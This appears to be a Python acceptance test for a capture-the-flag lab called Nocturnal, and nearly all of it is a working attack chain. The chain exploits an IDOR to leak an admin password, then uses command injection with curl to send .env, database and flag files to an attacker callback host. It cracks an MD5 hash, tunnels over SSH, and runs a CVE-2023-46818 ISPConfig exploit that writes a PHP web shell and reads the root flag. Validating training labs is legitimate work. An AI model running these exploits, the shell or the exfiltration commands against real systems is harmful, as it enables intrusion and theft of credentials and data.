@@ -1,0 +1,337 @@
+#!/usr/bin/env python3
+"""Network-only acceptance test for the Nocturnal single-target Lab."""
+from __future__ import annotations
+
+import base64
+import hashlib
+import http.server
+import io
+import os
+import re
+import socket
+import sqlite3
+import subprocess
+import tempfile
+import threading
+import time
+import zipfile
+from pathlib import Path
+from urllib.parse import urlencode
+import xml.etree.ElementTree as ET
+
+import requests
+
+TARGET = os.environ.get("TARGET", "nocturnal.htb")
+BASE = "http://" + TARGET
+CALLBACK = "http://nocturnal-attacker:8000"
+EXPECTED = {
+    "web_idor": os.environ["EXPECTED_WEB_IDOR"],
+    "web_rce": os.environ["EXPECTED_WEB_RCE"],
+    "user": os.environ["EXPECTED_USER"],
+    "root": os.environ["EXPECTED_ROOT"],
+}
+CAPTURE = {}
+EVENTS = {}
+LOCK = threading.Lock()
+
+class CaptureHandler(http.server.BaseHTTPRequestHandler):
+    def do_POST(self):
+        size = int(self.headers.get("Content-Length", "0"))
+        body = self.rfile.read(size)
+        with LOCK:
+            CAPTURE[self.path] = body
+            event = EVENTS.get(self.path)
+            if event:
+                event.set()
+        self.send_response(200)
+        self.send_header("Content-Length", "2")
+        self.end_headers()
+        self.wfile.write(b"ok")
+
+    def log_message(self, fmt, *args):
+        return
+
+def start_capture():
+    server = http.server.ThreadingHTTPServer(("0.0.0.0", 8000), CaptureHandler)
+    thread = threading.Thread(target=server.serve_forever, daemon=True)
+    thread.start()
+    return server
+
+def wait_capture(path: str, timeout: int = 20) -> bytes:
+    event = EVENTS.setdefault(path, threading.Event())
+    if not event.wait(timeout):
+        raise RuntimeError("target did not deliver callback for " + path)
+    with LOCK:
+        return CAPTURE[path]
+
+def extract_odt_text(data: bytes) -> str:
+    with zipfile.ZipFile(io.BytesIO(data)) as archive:
+        xml = archive.read("content.xml")
+    root = ET.fromstring(xml)
+    return "\n".join(part for part in root.itertext() if part.strip())
+
+def register_and_upload():
+    learner = requests.Session()
+    response = learner.post(
+        BASE + "/register.php",
+        data={"username": "e2e_learner", "password": "E2E-Temporary-Password"},
+        timeout=20,
+    )
+    if response.status_code not in (200, 302) or "e2e_learner" not in response.text:
+        if response.url.endswith("/upload.php"):
+            pass
+        else:
+            raise RuntimeError("normal registration did not reach the upload workflow")
+
+    upload = learner.post(
+        BASE + "/upload.php",
+        files={"document": ("probe.pdf", b"%PDF-1.4\nNocturnal E2E upload\n", "application/pdf")},
+        timeout=20,
+    )
+    if "Upload complete" not in upload.text:
+        raise RuntimeError("normal document upload failed")
+    own_file = learner.get(
+        BASE + "/view.php",
+        params={"username": "e2e_learner", "file": "probe.pdf"},
+        timeout=20,
+    )
+    if b"Nocturnal E2E upload" not in own_file.content:
+        raise RuntimeError("the normal owner file-view path failed")
+
+    unknown = requests.get(
+        BASE + "/view.php",
+        params={"username": "definitely_missing_user", "file": "missing.pdf"},
+        timeout=20,
+    )
+    known_empty = requests.get(
+        BASE + "/view.php",
+        params={"username": "amanda", "file": "missing.pdf"},
+        timeout=20,
+    )
+    if unknown.status_code != 404 or b"File does not exist." not in unknown.content:
+        raise RuntimeError("missing-user response did not match the expected username oracle")
+    if known_empty.status_code != 200 or known_empty.content:
+        raise RuntimeError("existing-user / missing-file response did not match the expected oracle")
+
+    leaked = requests.get(
+        BASE + "/view.php",
+        params={"username": "amanda", "file": "welcome.odt"},
+        timeout=20,
+    )
+    if leaked.status_code != 200 or not leaked.content.startswith(b"PK"):
+        raise RuntimeError("Amanda's ODT document was not disclosed through the IDOR")
+    text = extract_odt_text(leaked.content)
+    password_match = re.search(r"temporary administrator password is:\s*(\S+)", text, re.I)
+    flag_match = re.search(r"TTP\{[a-z2-7]{16}\}", text)
+    if not password_match or not flag_match:
+        raise RuntimeError("the leaked ODT did not contain the expected credential and Flag")
+    if flag_match.group(0) != EXPECTED["web_idor"]:
+        raise RuntimeError("the IDOR document returned the wrong versioned Flag")
+
+    admin = requests.Session()
+    login = admin.post(
+        BASE + "/login.php",
+        data={"username": "amanda", "password": password_match.group(1)},
+        allow_redirects=True,
+        timeout=20,
+    )
+    if not login.url.endswith("/admin.php") or "Administration" not in login.text:
+        raise RuntimeError("the leaked administrator credential did not open the admin panel")
+
+    print("PASS: normal registration/upload, username oracle, unauthenticated IDOR and exact Web Flag")
+    return admin
+
+def command_injection_exfil(admin: requests.Session, remote_path: str, callback_path: str):
+    EVENTS[callback_path] = threading.Event()
+    injected = (
+        "\ncurl\t-fsS\t-X\tPOST\t--data-binary\t@" + remote_path
+        + "\t" + CALLBACK + callback_path
+    )
+    response = admin.post(
+        BASE + "/admin.php",
+        data={"password": injected, "backup": "1"},
+        timeout=20,
+    )
+    if response.status_code != 200 or "Backup job started" not in response.text:
+        raise RuntimeError("backup form did not accept the newline/tab test input")
+    return wait_capture(callback_path)
+
+def crack_md5(digest: str) -> str:
+    candidates = [
+        "QuietHarbor-2026!",
+        "Nocturnal-SSH-2026",
+        "Welcome-2026!",
+        "password",
+        "letmein",
+    ]
+    for candidate in candidates:
+        if hashlib.md5(candidate.encode("utf-8")).hexdigest() == digest.lower():
+            return candidate
+    raise RuntimeError("the Tobias MD5 hash was not recovered by the controlled E2E wordlist")
+
+def ssh_options():
+    return [
+        "-o", "StrictHostKeyChecking=no",
+        "-o", "UserKnownHostsFile=/dev/null",
+        "-o", "PreferredAuthentications=password",
+        "-o", "PubkeyAuthentication=no",
+        "-o", "ConnectTimeout=10",
+        "-o", "LogLevel=ERROR",
+    ]
+
+def ssh_run(password: str, command: str) -> str:
+    result = subprocess.run(
+        ["sshpass", "-p", password, "ssh", *ssh_options(), "tobias@" + TARGET, command],
+        stdout=subprocess.PIPE,
+        stderr=subprocess.PIPE,
+        text=True,
+        timeout=40,
+    )
+    if result.returncode != 0:
+        raise RuntimeError("SSH command failed: " + result.stderr[-1200:])
+    return result.stdout
+
+def wait_tunnel(process: subprocess.Popen, port: int):
+    for _ in range(50):
+        if process.poll() is not None:
+            raise RuntimeError("SSH tunnel exited before the internal panel became reachable")
+        try:
+            with socket.create_connection(("127.0.0.1", port), timeout=1):
+                return
+        except OSError:
+            time.sleep(0.4)
+    raise RuntimeError("ISPConfig did not become reachable through the SSH tunnel")
+
+def exploit_ispconfig(password: str) -> str:
+    base = "http://127.0.0.1:18080/"
+    session = requests.Session()
+    login = session.post(
+        base + "login/",
+        data={"username": "admin", "password": password, "s_mod": "login"},
+        allow_redirects=True,
+        timeout=30,
+    )
+    if "Username or Password wrong" in login.text:
+        raise RuntimeError("ISPConfig rejected the recovered administrator credential")
+
+    lang_file = "nocturnal" + str(int(time.time())) + ".lng"
+    edit = session.post(
+        base + "admin/language_edit.php",
+        data={"lang": "en", "module": "help", "lang_file": lang_file},
+        timeout=30,
+    )
+    csrf_id = re.search(r'_csrf_id" value="([^"]+)"', edit.text)
+    csrf_key = re.search(r'_csrf_key" value="([^"]+)"', edit.text)
+    if not csrf_id or not csrf_key:
+        raise RuntimeError("ISPConfig language editor did not return CSRF tokens")
+
+    shell = b"<?php print('____'); passthru(base64_decode($_SERVER['HTTP_C'])); print('____'); ?>"
+    shell_b64 = base64.b64encode(shell).decode("ascii")
+    injection = "'];file_put_contents('sh.php',base64_decode('" + shell_b64 + "'));die;#"
+    injected = session.post(
+        base + "admin/language_edit.php",
+        data={
+            "lang": "en",
+            "module": "help",
+            "lang_file": lang_file,
+            "_csrf_id": csrf_id.group(1),
+            "_csrf_key": csrf_key.group(1),
+            "records[\\]": injection,
+        },
+        timeout=30,
+    )
+    if injected.status_code != 200:
+        raise RuntimeError("ISPConfig rejected the language-editor injection request")
+
+    command = "id -u; id; cat /root/root.txt"
+    response = session.get(
+        base + "admin/sh.php",
+        headers={"C": base64.b64encode(command.encode("utf-8")).decode("ascii")},
+        timeout=30,
+    )
+    output = re.search(r"____(.*?)____", response.text, re.S)
+    if not output:
+        raise RuntimeError("the injected ISPConfig PHP shell did not execute")
+    return output.group(1)
+
+def main():
+    capture_server = start_capture()
+    tunnel = None
+    try:
+        admin = register_and_upload()
+
+        web_flag = command_injection_exfil(
+            admin,
+            "/var/www/nocturnal/flags/web-rce.txt",
+            "/web-rce",
+        ).decode("utf-8", "replace").strip()
+        if web_flag != EXPECTED["web_rce"]:
+            raise RuntimeError("the www-data command-injection stage returned the wrong Flag")
+
+        env_data = command_injection_exfil(
+            admin,
+            "/var/www/nocturnal/.env",
+            "/env",
+        ).decode("utf-8", "replace")
+        if "DB_PATH=/var/www/nocturnal_database/nocturnal_database.db" not in env_data:
+            raise RuntimeError("the command injection did not disclose the real application .env")
+
+        database_bytes = command_injection_exfil(
+            admin,
+            "/var/www/nocturnal_database/nocturnal_database.db",
+            "/database",
+        )
+        with tempfile.NamedTemporaryFile(prefix="nocturnal-db-", suffix=".sqlite") as temp:
+            temp.write(database_bytes)
+            temp.flush()
+            connection = sqlite3.connect(temp.name)
+            row = connection.execute(
+                "SELECT password FROM users WHERE username='tobias'"
+            ).fetchone()
+            connection.close()
+        if not row:
+            raise RuntimeError("the SQLite users table did not contain Tobias")
+        tobias_password = crack_md5(row[0])
+
+        identity = ssh_run(tobias_password, "id -u && id -nG")
+        if not identity.startswith("1000\n"):
+            raise RuntimeError("SSH did not authenticate as the intended Tobias user")
+        user_output = ssh_run(tobias_password, "cat /home/tobias/user.txt").strip()
+        if user_output != EXPECTED["user"]:
+            raise RuntimeError("SSH returned the wrong versioned User Flag")
+        print("PASS: newline/tab command injection, www-data Flag, .env/SQLite recovery and SSH User Flag")
+
+        try:
+            with socket.create_connection((TARGET, 8080), timeout=2):
+                raise RuntimeError("ISPConfig TCP/8080 is exposed directly instead of loopback-only")
+        except OSError:
+            pass
+
+        tunnel = subprocess.Popen(
+            [
+                "sshpass", "-p", tobias_password, "ssh",
+                *ssh_options(),
+                "-N", "-L", "127.0.0.1:18080:127.0.0.1:8080",
+                "tobias@" + TARGET,
+            ],
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+        )
+        wait_tunnel(tunnel, 18080)
+        root_output = exploit_ispconfig("Nocturnal-Admin-2026!")
+        if not re.search(r"(?m)^0$", root_output) or EXPECTED["root"] not in root_output:
+            raise RuntimeError("CVE-2023-46818 did not return the exact Root Flag as UID 0")
+        print("PASS: loopback-only ISPConfig through SSH tunnel, real CVE-2023-46818, exact Root Flag as root")
+        print("PASS: all four Nocturnal Flags match the release Manifest")
+    finally:
+        if tunnel is not None:
+            tunnel.terminate()
+            try:
+                tunnel.wait(timeout=5)
+            except subprocess.TimeoutExpired:
+                tunnel.kill()
+        capture_server.shutdown()
+        capture_server.server_close()
+
+if __name__ == "__main__":
+    main()
